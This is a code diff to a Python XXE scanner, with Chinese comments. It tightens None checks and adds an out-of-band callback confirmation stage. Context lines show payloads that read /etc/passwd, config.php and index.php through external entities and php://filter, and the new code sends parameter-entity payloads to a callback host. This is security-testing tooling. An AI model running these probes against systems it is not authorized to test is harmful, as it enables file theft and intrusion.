@@ -99,7 +99,7 @@ class XXEScanner(BaseScanner):
     def _test(self, endpoint):
         # ---- 阶段 1：存在性 ----
         r = self._post_xml(endpoint, PROBE)
-        if not r or not r.text:
+        if r is None or not r.text:
             return None
         body = r.text or ""
         parses = MARKER in body and PROBE not in body
@@ -123,7 +123,7 @@ class XXEScanner(BaseScanner):
         # ---- 阶段 2：外部实体读文件 ----
         for entity_url, label in TARGET_FILES:
             rr = self._post_xml(endpoint, build_file_payload(entity_url))
-            if not rr or not rr.text:
+            if rr is None or not rr.text:
                 continue
             content = self._extract_file(rr.text)
             if content:
@@ -140,7 +140,7 @@ class XXEScanner(BaseScanner):
         for target in ("/etc/passwd", "index.php", "config.php"):
             url = PHP_FILTER + target
             rr = self._post_xml(endpoint, build_file_payload(url))
-            if not rr or not rr.text:
+            if rr is None or not rr.text:
                 continue
             blob = self._b64_blob(rr.text)
             if blob:
@@ -155,16 +155,32 @@ class XXEScanner(BaseScanner):
 
         # ---- 阶段 4：OOB ----
         canary = getattr(self.config, "canary", "")
-        if canary_usable(canary):
-            rr = self._post_xml(endpoint, build_oob_payload(canary))
+        oob = getattr(self.ctx, "oob", None)
+        oob_ok = oob is not None and oob.usable()
+        if oob_ok or canary_usable(canary):
+            token = oob.register("xxe", endpoint) if oob_ok else ""
+            if oob_ok:
+                host = oob.callback_host(token)
+                path = f"/{token}" if oob.mode == "local" else "/xxe.dtd"
+            else:
+                host, path = canary, "/xxe.dtd"
+            rr = self._post_xml(endpoint, build_oob_payload(host, path))
             state = "请求已发出" if rr is not None else "请求失败"
-            log("INFO", f"  OOB 探测（{canary}）：{state}，请到 collaborator 查看 DNS/HTTP 回连")
-            self.add("XXE 注入", "MEDIUM",
-                     "已发送带外（OOB）参数实体，若 collaborator 收到回连即证明可利用"
-                     "（可升级为文件外带）",
-                     evidence=f"payload → http://{canary}/xxe.dtd",
-                     url=endpoint, confidence="疑似",
-                     tag=f"xxe-oob:{endpoint}")
+            log("INFO", f"  OOB 探测（{host}）：{state}，请到 collaborator 查看 DNS/HTTP 回连")
+            hits = oob.hits(wait=2, token=token) if oob_ok else []
+            if hits:
+                self.add("XXE 注入", "CRITICAL",
+                         "OOB 参数实体回连确认，XXE 可利用（可升级为文件外带）",
+                         evidence=f"token={token} 回连 {len(hits)} 次",
+                         url=endpoint, confidence="确认",
+                         tag=f"xxe-oob:{endpoint}")
+            else:
+                self.add("XXE 注入", "MEDIUM",
+                         "已发送带外（OOB）参数实体，若 collaborator 收到回连即证明可利用"
+                         "（可升级为文件外带）",
+                         evidence=f"payload → http://{host}{path}",
+                         url=endpoint, confidence="疑似",
+                         tag=f"xxe-oob:{endpoint}")
         return endpoint
 
     # ---------- 内容提取 ----------
